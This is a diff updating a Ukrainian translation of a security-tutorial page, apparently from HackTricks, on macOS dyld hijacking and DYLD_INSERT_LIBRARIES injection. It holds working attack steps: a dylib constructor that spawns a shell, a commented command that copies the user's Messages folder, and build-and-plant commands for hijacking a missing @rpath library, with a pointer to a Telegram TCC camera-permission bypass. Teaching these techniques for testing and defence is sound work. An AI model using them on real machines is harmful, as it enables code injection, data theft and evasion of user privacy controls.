@@ -1,10 +1,11 @@
-# Hijacking macOS Dyld і DYLD_INSERT_LIBRARIES
+# <span class="translation-source-anchor" id="macos-dyld-hijacking--dyld_insert_libraries"></span>Захоплення Dyld у macOS і DYLD_INSERT_LIBRARIES
 
 {{#include ../../../../banners/hacktricks-training.md}}
 
-## Базовий приклад DYLD_INSERT_LIBRARIES
+## <span class="translation-source-anchor" id="dyld_insert_libraries-basic-example"></span>Базовий приклад DYLD_INSERT_LIBRARIES
 
-**Library для ін’єкції**, щоб виконати shell:
+**Бібліотека для впровадження** , щоб виконати командну оболонку:
+
 ```c
 // gcc -dynamiclib -o inject.dylib inject.c
 
@@ -22,7 +23,9 @@ void myconstructor(int argc, const char **argv)
     //system("cp -r ~/Library/Messages/ /tmp/Messages/");
 }
 ```
+
 Бінарний файл для атаки:
+
 ```c
 // gcc hello.c -o hello
 #include <stdio.h>
@@ -33,13 +36,16 @@ int main()
     return 0;
 }
 ```
-Ін’єкція:
+
+Injection:
+
 ```bash
 DYLD_INSERT_LIBRARIES=inject.dylib ./hello
 ```
-## Приклад Dyld Hijacking
 
-The targeted vulnerable binary is `/Applications/VulnDyld.app/Contents/Resources/lib/binary`.
+## <span class="translation-source-anchor" id="dyld-hijacking-example"></span>Приклад захоплення Dyld
+
+Цільовий вразливий бінарний файл — `/Applications/VulnDyld.app/Contents/Resources/lib/binary`.
 
 {{#tabs}}
 {{#tab name="entitlements"}}
@@ -51,6 +57,7 @@ The targeted vulnerable binary is `/Applications/VulnDyld.app/Contents/Resources
 {{#endtab}}
 
 {{#tab name="LC_RPATH"}}
+
 ```bash
 # Check where are the @rpath locations
 otool -l "/Applications/VulnDyld.app/Contents/Resources/lib/binary" | grep LC_RPATH -A 2
@@ -62,9 +69,11 @@ otool -l "/Applications/VulnDyld.app/Contents/Resources/lib/binary" | grep LC_RP
       cmdsize 32
          path @loader_path/../lib2 (offset 12)
 ```
+
 {{#endtab}}
 
 {{#tab name="@rpath"}}
+
 ```bash
 # Check libraries loaded using @rpath and the versions used
 otool -l "/Applications/VulnDyld.app/Contents/Resources/lib/binary" | grep "@rpath" -A 3
@@ -74,6 +83,7 @@ otool -l "/Applications/VulnDyld.app/Contents/Resources/lib/binary" | grep "@rpa
 compatibility version 1.0.0
 # Check the versions
 ```
+
 {{#endtab}}
 {{#endtabs}}
 
@@ -82,7 +92,8 @@ compatibility version 1.0.0
 - `/Applications/VulnDyld.app/Contents/Resources/lib/lib.dylib`
 - `/Applications/VulnDyld.app/Contents/Resources/lib2/lib.dylib`
 
-Однак першої не існує:
+Однак першої бібліотеки не існує:
+
 ```bash
 pwd
 /Applications/VulnDyld.app
@@ -90,7 +101,9 @@ pwd
 find ./ -name lib.dylib
 ./Contents/Resources/lib2/lib.dylib
 ```
-Отже, її можна hijack! Створіть library, яка **виконує довільний code і експортує ті самі функціональні можливості**, що й легітимна library, повторно експортуючи її. І не забудьте скомпілювати її з очікуваними versions:
+
+Отже, її можна перехопити! Створіть бібліотеку, яка **виконує довільний код і експортує ті самі функції** , що й справжня бібліотека, повторно експортувавши її. І не забудьте скомпілювати її з очікуваними версіями:
+
 ```objectivec:lib.m
 #import <Foundation/Foundation.h>
 
@@ -99,12 +112,16 @@ void custom(int argc, const char **argv) {
     NSLog(@"[+] dylib hijacked in %s", argv[0]);
 }
 ```
-Надайте текст файлу для перекладу.
+
+Скомпілюйте її:
+
 ```bash
 gcc -dynamiclib -current_version 1.0 -compatibility_version 1.0 -framework Foundation /tmp/lib.m -Wl,-reexport_library,"/Applications/VulnDyld.app/Contents/Resources/lib2/lib.dylib" -o "/tmp/lib.dylib"
 # Note the versions and the reexport
 ```
-Шлях повторного експорту, створений у бібліотеці, є відносним щодо loader; змінимо його на абсолютний шлях до бібліотеки, яку потрібно експортувати:
+
+Шлях повторного експорту, створений у бібліотеці, є відносним до завантажувача. Замінимо його на абсолютний шлях до бібліотеки, яку потрібно експортувати:
+
 ```bash
 #Check relative
 otool -l /tmp/lib.dylib| grep REEXPORT -A 2
@@ -121,11 +138,14 @@ otool -l /tmp/lib.dylib| grep REEXPORT -A 2
       cmdsize 128
          name /Applications/Burp Suite Professional.app/Contents/Resources/jre.bundle/Contents/Home/lib/libjli.dylib (offset 24)
 ```
-Насамкінець просто скопіюйте його до **захопленого розташування**:
+
+Нарешті, просто скопіюйте її до **перехопленого розташування**:
+
 ```bash
 cp lib.dylib "/Applications/VulnDyld.app/Contents/Resources/lib/lib.dylib"
 ```
-І **виконайте** binary і перевірте, що **library було завантажено**:
+
+І **запустіть** бінарний файл та перевірте, чи **завантажилася бібліотека**:
 
 <pre class="language-context"><code class="lang-context">"/Applications/VulnDyld.app/Contents/Resources/lib/binary"
 <strong>2023-05-15 15:20:36.677 binary[78809:21797902] [+] dylib hijacked in /Applications/VulnDyld.app/Contents/Resources/lib/binary
@@ -133,16 +153,18 @@ cp lib.dylib "/Applications/VulnDyld.app/Contents/Resources/lib/lib.dylib"
 </code></pre>
 
 > [!TIP]
-> Корисний writeup про те, як використати цю вразливість для зловживання дозволами Telegram на доступ до камери, можна знайти за посиланням [https://danrevah.github.io/2023/05/15/CVE-2023-26818-Bypass-TCC-with-Telegram/](https://danrevah.github.io/2023/05/15/CVE-2023-26818-Bypass-TCC-with-Telegram/) <sup>[[1]](#references)</sup>
+> Чудовий опис того, як скористатися цією вразливістю, щоб обійти дозвіл Telegram на використання камери, можна знайти в [https://danrevah.github.io/2023/05/15/CVE-2023-26818-Bypass-TCC-with-Telegram/](https://danrevah.github.io/2023/05/15/CVE-2023-26818-Bypass-TCC-with-Telegram/) <sup>[[1]](#references)</sup>
 
-## Більший масштаб
+## <span class="translation-source-anchor" id="bigger-scale"></span>У більшому масштабі
 
-Якщо ви плануєте спробувати інжектити libraries у неочікувані binaries, можна перевіряти event messages, щоб визначити, коли library завантажується всередині process (у цьому випадку видаліть printf і виконання `/bin/bash`).
+Якщо ви плануєте спробувати впровадити бібліотеки в неочікувані бінарні файли, можна переглянути повідомлення про події, щоб з’ясувати, коли бібліотека завантажується в процес (у цьому випадку приберіть printf і запуск `/bin/bash`).
+
 ```bash
 sudo log stream --style syslog --predicate 'eventMessage CONTAINS[c] "[+] dylib"'
 ```
+
 ## <span class="translation-source-anchor" id="references"></span>Джерела
 
-- [1] [CVE-2023-26818 - Обхід TCC за допомогою Telegram у macOS](https://danrevah.github.io/2023/05/15/CVE-2023-26818-Bypass-TCC-with-Telegram/)
+- [1] [CVE-2023-26818 — обхід TCC за допомогою Telegram у macOS](https://danrevah.github.io/2023/05/15/CVE-2023-26818-Bypass-TCC-with-Telegram/)
 
 {{#include ../../../../banners/hacktricks-training.md}}
